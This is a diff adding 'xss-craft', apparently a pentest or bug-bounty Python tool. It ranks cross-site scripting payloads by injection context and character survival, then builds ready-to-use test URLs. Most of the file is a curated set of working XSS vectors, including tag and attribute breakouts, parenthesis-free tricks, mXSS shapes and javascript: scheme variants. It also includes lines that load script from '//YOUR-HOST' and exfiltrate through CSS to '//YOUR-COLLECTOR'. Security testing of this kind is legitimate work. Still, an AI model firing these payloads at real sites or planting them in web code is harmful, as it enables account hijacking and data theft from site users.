@@ -1,0 +1,239 @@
+#!/usr/bin/env python3
+"""xss-craft — turn xss-probe findings into ranked, ready-to-try payloads. Offline: sends nothing.
+
+  xss-craft                                   # every record in findings/xss/probe.jsonl
+  xss-craft -f findings/xss/probe.jsonl --only LIKELY --top 8
+  xss-craft --context 'attr-double:value@input' --survive '"=()' --encoded '<>'
+  xss-craft --context js-string-single --survive "'();/" --csp "script-src 'self'"
+
+For each reflection it uses the exact context (html-text, attr-double:href(dangerous-attr)@a,
+js-string-single, rcdata(textarea), css, html-comment, ...) and the per-character survival
+from xss-probe to rank:
+  OK       every special char the payload needs was seen surviving
+  UNTESTED needs chars xss-probe doesn't probe (space & # : % etc.) — try it, cheap
+  (dropped) needs a char that was seen ENCODED
+Curated breakouts first, then matching vectors from the corpus (bin/xss-gadgets).
+Each line ends with a ready test URL (payload placed in the reflecting param).
+Payloads are proof-only (alert(document.domain) / print()).
+"""
+import json, os, re, sys, urllib.parse, importlib.machinery, importlib.util
+
+HERE = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
+PROBED = set("<>\"'`\\(){}$;/=")
+SPECIAL = PROBED | set("&#:%[]!")
+P = "alert(document.domain)"
+
+def gadgets_mod():
+    try:
+        ld = importlib.machinery.SourceFileLoader("xss_gadgets", os.path.join(HERE, "bin", "xss-gadgets"))
+        spec = importlib.util.spec_from_loader("xss_gadgets", ld)
+        m = importlib.util.module_from_spec(spec); ld.exec_module(m); return m
+    except Exception:
+        return None
+
+def curated(ctx):
+    """(payload, note, needs_interaction) for a context string."""
+    base = ctx.split("@")[0]
+    tag = ctx.split("@")[1] if "@" in ctx else ""
+    attr = base.split(":")[1].split("(")[0] if ":" in base else ""
+    L = []
+    def add(p, note="", inter=False): L.append((p, note, inter))
+    tagbreak = [
+        (f"<img src=x onerror={P}>", ""), (f"<svg onload={P}>", ""),
+        (f"<details open ontoggle={P}>", "beats img/svg blocklists"),
+        (f"<input autofocus onfocus={P}>", ""),
+        (f"<x style=display:block;content-visibility:auto oncontentvisibilityautostatechange={P}>", "exotic event, auto, all browsers"),
+        ("<svg onload=alert`1`>", "no parentheses"),
+        ("<svg onload=onerror=alert;throw/**/document.domain>", "no parentheses (throw trick)"),
+        (f"<math><mtext><table><mglyph><style><img src=x onerror={P}>", "mXSS shape for old sanitizers (ch.05)"),
+        (f"<iframe srcdoc=\"<img src=x onerror=parent.{P}>\">", "srcdoc = separate parse"),
+        (f"<a href=javascript:{P}>click</a>", "needs a click"),
+    ]
+    if base in ("html-text", "tag-inner") or base.startswith("rcdata") or base in ("html-comment", "css"):
+        prefix = {"html-text": "", "tag-inner": ">"}.get(base, "")
+        if base.startswith("rcdata"):
+            prefix = "</" + base[base.find("(") + 1:-1] + ">"
+        if base == "html-comment":
+            prefix = "-->"
+            add(f"--!><img src=x onerror={P}>", "--!> also closes a comment")
+        if base == "css":
+            prefix = "</style>"
+            add("}*{background:url(//YOUR-COLLECTOR/css)}", "CSS-only? -> chapter 12 exfil")
+        if base == "tag-inner":
+            add(f" autofocus onfocus={P} tabindex=1 x=", "stay inside the tag", False)
+            add(f" style=display:block;content-visibility:auto oncontentvisibilityautostatechange={P} x=", "inside the tag, auto")
+        for p, n in tagbreak:
+            add(prefix + p, n, "click" in n)
+        add("{{constructor.constructor('alert(document.domain)')()}}", "only if AngularJS/Vue renders this text (CSTI)")
+    elif base.startswith("attr-"):
+        q = {"attr-double": '"', "attr-single": "'", "attr-unquoted": ""}[base.split(":")[0]]
+        dangerous = "dangerous-attr" in ctx
+        if attr.startswith("on"):
+            add(P, "value IS JavaScript")
+            add(f"{q and '&' + ('quot' if q == chr(34) else 'apos') + ';'}-{P}-{q and '&' + ('quot' if q == chr(34) else 'apos') + ';'}",
+                "entities decode inside attributes -> break the JS string in the handler")
+            add(f"');{P}//", "handler like go('INPUT')")
+            add(f"&#39;);{P}//", "same, entity-encoded quote")
+        if dangerous and attr in ("href", "src", "action", "formaction", "data", "xlink:href"):
+            add(f"javascript:{P}", "click for href/action; auto for iframe/embed/object src")
+            add("javascript:alert&lpar;document.domain&rpar;", "entity-encoded parens")
+            add("java&#x09;script:alert(document.domain)", "tab inside the scheme")
+            add("jAvAsCrIpT:alert(document.domain)", "case")
+            add("data:text/html,<script>alert(document.domain)</script>", "iframe/object: opaque origin (weak); for <a> top-nav blocked")
+            if attr == "src" and tag == "script" or attr == "src" and tag == "":
+                add("//YOUR-HOST/x.js", "script src: load your own JS")
+        if attr == "srcdoc":
+            add("&lt;img src=x onerror=parent.alert(document.domain)&gt;", "srcdoc decodes entities")
+        if q:
+            add(f"{q}><img src=x onerror={P}>", "break out of attribute and tag")
+            add(f"{q} autofocus onfocus={P} x={q}", "stay in the tag")
+            add(f"{q} onfocus={P} autofocus tabindex=1 x={q}", "")
+            add(f"{q} style=display:block;content-visibility:auto oncontentvisibilityautostatechange={P} x={q}",
+                "auto even in <link>/<meta>/hidden inputs (ch.13)")
+            if tag in ("input", "meta", "link") or "hidden" in ctx:
+                add(f"{q} hidden=until-found id=hbxbm onbeforematch={P} x={q}", "then append #hbxbm to the URL (Firefox; test Chrome)")
+                add(f"{q} accesskey=x onclick={P} x={q}", "hidden input: Alt+Shift+X", True)
+                add(f"{q} popover id=hbxp onbeforetoggle={P} x={q}", "needs a popovertarget button (reuse the page's id)", True)
+            add(f"{q} onmouseover={P} x={q}", "hover", True)
+        else:
+            add(f" onfocus={P} autofocus x", "needs a space (or %09/%0c)")
+            add(f"><img src=x onerror={P}>", "")
+            add(f"%09onfocus={P}%09autofocus", "tab as separator (URL-encoded)")
+    elif base.startswith("js-"):
+        if "json" in ctx or base == "js-code":
+            add(f"</script><img src=x onerror={P}>", "closing script beats any JS escaping")
+        if base == "js-code":
+            add(f"{P}", "already in code position"); add(f";{P}//", ""); add(f"-{P}-", "")
+        q = {"js-string-single": "'", "js-string-double": '"', "js-template": "`"}.get(base.split("(")[0])
+        if q in ("'", '"'):
+            add(f"{q}-{P}-{q}", "expression keeps syntax valid")
+            add(f"{q};{P}//", "")
+            add(f"\\{q}-{P}//", "if the quote gets backslash-escaped but backslash doesn't")
+            add(f"</script><img src=x onerror={P}>", "HTML parser closes the script first")
+            add(f"{q}-alert`1`-{q}", "no parentheses")
+            add(f"{q}-[onerror=alert][0]+-{{}}+-[throw/**/1]-{q}", "parentheses AND backtick free (corpus has more)")
+        if q == "`":
+            add("${" + P + "}", "template interpolation"); add(f"`-{P}-`", "")
+    return L
+
+def needed(p):
+    return {ch for ch in p if ch in SPECIAL}
+
+def grade(p, survive, encoded):
+    need = needed(p)
+    if need & set(encoded):
+        return None, need & set(encoded)
+    unt = {c for c in need if c not in PROBED and c not in survive}
+    return ("OK" if not unt else "UNTESTED"), unt
+
+def corpus_extra(ctx, survive, encoded, G, top):
+    if not G or not os.path.exists(G.INDEX): return []
+    idx = G.load(); base = ctx.split("@")[0]; tag = ctx.split("@")[1] if "@" in ctx else ""
+    out = []
+    if base.startswith("js-string-single"):
+        out = [p["code"] for p in idx["payloads"] if p["context"] == "js_string_single"]
+    elif base.startswith("attr-") and ":" in base and base.split(":")[1].startswith("on"):
+        out = [p["code"] for p in idx["payloads"] if p["context"] == "event_handler_js_string_single"]
+    elif base.startswith("attr-") and "dangerous-attr" in ctx:
+        out = [p["code"] for p in idx["payloads"] if p["context"] == "attribute_href"]
+    elif base.startswith("attr-double"):
+        out = [p["code"] for p in idx["payloads"] if p["context"] == "attribute_double"]
+        for e in idx["events"]:
+            c = e["code"]
+            if e["interaction"] or e["tag"] not in (tag, "*") or not c.startswith("<") or ">" not in c:
+                continue
+            m = re.match(r"<[\w*]+\s+([^<>\"]*)>", c)     # attributes of the first tag only
+            if m and "<" not in c[c.index(">") + 1:].replace("</" + e["tag"], ""):
+                out.append('" ' + m.group(1).strip() + ' x="')
+    elif base.startswith("attr-unquoted"):
+        out = [p["code"] for p in idx["payloads"] if p["context"] == "attribute_unquoted"]
+    elif base in ("html-text", "tag-inner") or base.startswith("rcdata") or base == "html-comment":
+        out = [e["code"].replace("*", "x") for e in idx["events"] if not e["interaction"] and "chrome" in e["browsers"]]
+        out += [p["code"] for p in idx["payloads"] if p["cat"] in ("restricted_characters", "math_ml", "special_tags")
+                and not p["context"] and p["code"].startswith("<") and "_string" not in p["desc"]]
+    res, seen = [], set()
+    for c in sorted(set(out), key=len):
+        g, extra = grade(c, survive, encoded)
+        if g and c not in seen:
+            seen.add(c); res.append((c, g, extra))
+        if len(res) >= top: break
+    return res
+
+def put(url, param, payload):
+    if not url or not param: return ""
+    s = urllib.parse.urlsplit(url); q = urllib.parse.parse_qsl(s.query, keep_blank_values=True)
+    if any(k == param for k, _ in q): q = [(k, payload if k == param else v) for k, v in q]
+    else: q.append((param, payload))
+    return urllib.parse.urlunsplit(s._replace(query=urllib.parse.urlencode(q, quote_via=urllib.parse.quote)))
+
+def craft(rec, top, G):
+    survive, encoded = rec.get("survive", ""), rec.get("encoded", "")
+    print("=" * 100)
+    print(f"{rec.get('url','(manual)')}  param={rec.get('param') or rec.get('header','?')}  verdicts={rec.get('verdicts','')}")
+    print(f"survive: {survive or '-'}   encoded: {encoded or '-'}   csp: {rec.get('csp','?')}")
+    if rec.get("header"):
+        print("  header reflection: self-only unless cached/stored -> chapter 07 cache poisoning / 13 G"); return
+    csp_raw = rec.get("csp_raw")
+    if csp_raw and G:
+        F, gad, _ = G.analyse_csp(csp_raw)
+        hi = [f for f in F if f[0] in ("HIGH", "MED")]
+        blocks_inline = not any("unsafe-inline" in f[1] for f in F) and not any("no script-src" in f[1] for f in F)
+        if blocks_inline:
+            print("  !! CSP likely blocks inline handlers/scripts -> prefer CSP-bypass routes:")
+        for s, f, h in hi[:5]: print(f"     [{s}] {f} -> {h}")
+        for g in gad[:4]: print(f"     gadget on {g['host']}: {g['gadget'][:160]}")
+    for ctx in dict.fromkeys(rec.get("contexts") or []):
+        print(f"\n  context: {ctx}")
+        shown = dropped = 0
+        graded = []
+        for p, note, inter in curated(ctx):
+            g, extra = grade(p, survive, encoded)
+            if not g: dropped += 1; continue
+            graded.append((g != "OK", inter, p, note, g, extra))
+        graded.sort(key=lambda x: (x[0], x[1]))
+        for _, inter, p, note, g, extra in graded:
+            if shown >= top: break
+            shown += 1
+            flag = g + (f"(needs {''.join(sorted(extra))})" if extra else "") + (" click" if inter else "")
+            print(f"   {flag:<22} {p}{'   # ' + note if note else ''}")
+            u = put(rec.get("url"), rec.get("param"), p)
+            if u: print(f"   {'':<22} -> {u}")
+        if dropped: print(f"   ({dropped} curated payload(s) dropped: need encoded chars)")
+        ex = corpus_extra(ctx, survive, encoded, G, max(3, top // 2))
+        if ex:
+            print("   corpus:")
+            for c, g, extra in ex:
+                print(f"   {g + ('(needs ' + ''.join(sorted(extra)) + ')' if extra else ''):<22} {c[:220]}")
+        if not shown and not ex:
+            print("   nothing survives for a script payload -> try: other encodings (ch.06), double-decoding,"
+                  " Unicode overflow/normalization (ch.13), or scriptless (ch.12)")
+
+def main():
+    a = sys.argv[1:]
+    if a and a[0] in ("-h", "--help"): print(__doc__); return
+    def opt(n, d=None):
+        if n in a:
+            i = a.index(n); v = a[i + 1]; del a[i:i + 2]; return v
+        return d
+    top = int(opt("--top", "6")); only = opt("--only")
+    ctx = opt("--context"); G = gadgets_mod()
+    if ctx:
+        enc = opt("--encoded", ""); sv = opt("--survive", "")
+        if not enc: enc = "".join(c for c in PROBED if c not in sv)
+        craft({"contexts": [ctx], "survive": sv, "encoded": enc, "csp": "manual", "csp_raw": opt("--csp"),
+               "url": opt("--url"), "param": opt("--param")}, top, G); return
+    f = opt("-f", os.path.join(HERE, "findings", "xss", "probe.jsonl"))
+    if not os.path.exists(f): sys.exit(f"no {f} — run bin/xss-probe first, or use --context")
+    seen = set()
+    for line in open(f):
+        try: r = json.loads(line)
+        except Exception: continue
+        k = (r.get("url"), r.get("param"), r.get("header"), tuple(r.get("contexts") or []))
+        if k in seen: continue
+        seen.add(k)
+        if only and not any(only in v for v in r.get("verdicts", [])): continue
+        craft(r, top, G)
+
+if __name__ == "__main__":
+    try: main()
+    except BrokenPipeError: pass
